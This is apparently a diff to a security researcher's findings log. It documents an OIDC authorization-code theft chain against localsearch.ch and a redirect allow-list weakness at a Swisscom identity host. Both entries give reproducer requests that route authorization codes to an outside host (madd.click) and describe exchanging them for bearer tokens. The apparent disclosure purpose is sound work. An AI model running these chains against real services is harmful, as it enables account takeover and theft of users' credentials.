@@ -84,3 +84,26 @@
 - **Confidence:** confirmed (code)
 - **Chain potential:** token fixation / self-XSS-class only unless the token is echoed or stored; low alone. Noted for completeness.
 - **Evidence:** main-FWUAU7UJ.js `Oa(){ return new URLSearchParams(location.search).get("token") || Ee.getTokenFromBrowser() }` → `ka({token})` → bootstrap private.
+
+## [2026-12-28 02:40] cap.app.localsearch.ch — open redirect strips only the first `code=` → completes the localsearch OIDC v2 code-theft chain
+- **Phase:** 3 (redirect_uri looseness + open redirector → code theft), chained with 5b (no PKCE/client auth at exchange)
+- **Confidence:** confirmed (every hop with marker codes, unauthenticated); final own-account login pending (RUN2_RESULTS.md §0 on the researcher's machine)
+- **Chain potential:** full business-account ATO: `/v2/oidc/login?redirect_url=U` (any *.localsearch.ch URL) → AS → `/v2/oidc/callback` appends `code=C` to U → `cap…/oidc/clear-cookies?redirect=https://attacker/?x=1&code=first&code=C` → `302 https://attacker/?x=1&code=C` → `POST /v2/oidc/cookie {client_id,code,redirect_url}` (CORS *, no secret) → 24 h bearer
+- **Why it matters:** the one hop that was missing on 2026-12-27 (91-host sweep negative) exists on a host found by vhost brute force of `*.app.localsearch.ch`; same module on claiming.localsearch.ch, cap.beta, claiming.beta.
+- **Reproducer:**
+  ```
+  GET https://cap.app.localsearch.ch/oidc/clear-cookies?redirect=https%3A%2F%2Fmadd.click%2Fqz%3Fx%3D1&code=first&code=qzMARK  → 302 https://madd.click/qz?x=1&code=qzMARK
+  GET https://oidc-client.app.localsearch.ch/v2/oidc/callback?redirect_url=<U>&code=qzMARK → 302 <U>&code=qzMARK
+  GET https://oidc-client.app.localsearch.ch/v2/oidc/login?client_id=customer-apps&redirect_url=<U> → 302 auth.localsearch.ch/oauth/authorize?…redirect_uri=…callback?redirect_url=<U>
+  ```
+- **Evidence:** Location headers above (cloud, 2026-12-28, no cookies); exchange proven on own account 2026-12-27 (RESULTS.md §21d)
+- **Next step:** one own-account login through the crafted link, exchange the received code at /v2/oidc/cookie, read /v2/oidc/user → file (draft: REPORT_LOCALSEARCH_DRAFT.md)
+
+## [2026-12-28 02:10] identity.prod.mdl.swisscom.ch — redirect_uri allow-list also covers *.prod.mdl.swisscom.ch, *.transfer.mycloud.ch, *.desktop.mycloud.ch; identity's own /oidc/login is an accepted target
+- **Phase:** 3
+- **Confidence:** needs-follow-up (allow-list confirmed unauthenticated; post-login behaviour of `/oidc/login?redirect_uri=ext` needs a session)
+- **Chain potential:** would make #10 (myCloud code-to-zone + unbound exchange) one-click if `/oidc/login`'s REDIRECT_URI cookie or `/init-login` ever forwards off-zone
+- **Why it matters:** 50 prod.mdl microservice hosts and 34 mycloud zone hosts were hunted for a query-leaking page (negative); the identity host itself is the last untested target.
+- **Reproducer:** `https://identity.prod.mdl.swisscom.ch/login?client_id=mycloud&response_type=code&scope=openid&state=qzR&redirect_uri=https%3A%2F%2Fidentity.prod.mdl.swisscom.ch%2Foidc%2Flogin%3Fredirect_uri%3Dhttps%3A%2F%2Fmadd.click%2Fqz` (login, record the chain)
+- **Evidence:** `/oidc/login` → 302 `/oauth2/authorization/swisscom-login` + `Set-Cookie REDIRECT_URI=<b64 full URL>`; `/init-login` same allow-list
+- **Next step:** one logged-in run (RUN2_RESULTS.md §2)
